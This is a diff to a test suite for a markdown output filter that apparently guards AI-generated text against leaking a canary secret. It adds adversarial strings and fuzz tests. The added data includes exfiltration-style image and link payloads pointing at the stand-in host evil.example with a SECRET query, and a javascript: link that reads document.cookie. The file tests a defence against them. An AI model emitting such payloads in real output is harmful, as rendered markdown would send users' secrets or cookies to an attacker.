@@ -78,6 +78,14 @@ ADVERSARIAL = [
     "text  \n[1]: //evil.example/p.png\n![1] [1]",
     "*[1]: //evil.example/p.png*\n![1] [1]",
     "> [9]: //evil.example/p.png\n![9] [1]",
+    # a citation that loses its target must not join the next parenthesis into a new link
+    "[1](a)(//evil.example/p.png?d=SECRET)",
+    "Revenue is 5M [1](x)(//evil.example/c?q=SECRET) ok",
+    "[1]()(//evil.example/x)",
+    "[" + chr(0x0661) + "](a)(//evil.example/x)",
+    "[1](a)(javascript:alert(document.cookie))",
+    "[1](a)(b)(c) [2](d)(e)",
+    "[9](a)(//evil.example/x) [1]",
 ]
 
 
@@ -402,6 +410,7 @@ FUZZ_PIECES = [
     *["1", "2", "9", ",", ", ", ":", "'", '"', "qx-", "qx-0123", "456789abcdef"],
     *[CANARY, CANARY[:7], "[1]", "[2, 9]", "[x](", "//evil.example/", "evil.example"],
     *[".", "*", "_", chr(0x200B), chr(0xE0041), "a" * 30],
+    *["(a)", "(//evil.example/x)", "()", "[1](a)", "[2](", "(b)(", "\\\\evil.example"],
 ]
 
 
@@ -527,3 +536,34 @@ def test_a_commonmark_renderer_finds_no_image_or_link_in_fuzzed_filtered_text() 
             continue
 
         assert not renders_a_remote_resource(output), f"{text!r} -> {output!r}"
+
+
+DENSE_PIECES = ["[", "]", "(", ")", "1", "2", "9", "a", "!", ":", " ", "\n", ">", "-", "//x", "<"]
+
+
+def test_a_dense_fuzz_of_brackets_and_parentheses_never_leaves_a_link_or_a_definition() -> None:
+    rng = random.Random(20261117)
+    for _ in range(4000):
+        text = "".join(rng.choice(DENSE_PIECES) for _ in range(rng.randint(1, 18)))
+        whole, whole_filter = run([text])
+        one_by_one, _ = run(list(text))
+
+        assert one_by_one == whole, f"{text!r}"
+        assert "](" not in whole, f"{text!r} -> {whole!r}"
+        assert "]:" not in whole, f"{text!r} -> {whole!r}"
+        assert not renders_a_remote_resource(whole), f"{text!r} -> {whole!r}"
+        assert whole_filter.verdict is not Verdict.CANARY_LEAKED
+
+
+def test_a_very_long_address_does_not_hold_the_stream_back_until_the_end() -> None:
+    text = "See http://" + "a" * 5000 + " done [1]"
+    output_filter = OutputFilter(canary=CANARY, valid_citations=VALID)
+    emitted_before_the_end = ""
+    for character in text[:-9]:
+        emitted_before_the_end += output_filter.feed(character)
+    whole, _ = run([text])
+
+    assert emitted_before_the_end.startswith("See ")
+    assert len(emitted_before_the_end) > 2_000  # the address was released in step, not at the end
+    assert "http://" not in whole
+    assert run(list(text))[0] == whole
